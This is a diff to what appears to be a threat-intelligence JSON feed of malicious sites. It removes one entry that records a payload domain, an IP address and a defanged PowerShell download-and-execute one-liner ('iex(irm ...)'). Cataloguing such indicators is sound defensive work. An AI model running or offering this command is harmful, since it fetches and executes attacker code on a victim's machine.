@@ -1139,27 +1139,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxpo9a2y00wz0omluaw7co5g",
     "ScannedAt": "2026-12-16T05:10:25.190000+00:00"
-  },
-  {
-    "UrlDomain": "celsiusjuice.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://nersdeoyioyrpr.com/h"
-    ],
-    "IP": [
-      "172.67.201.148"
-    ],
-    "Related": [
-      {
-        "Value": "nersdeoyioyrpr.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "iex(irm nersdeoyioyrpr[.]com/h)",
-    "ResolvedDownloadUrl": [
-      "https://nersdeoyioyrpr.com/h"
-    ],
-    "ReportId": "cmxpn8i4q00w60oml578gbl9p",
-    "ScannedAt": "2026-12-16T04:41:49.241000+00:00"
   }
 ]
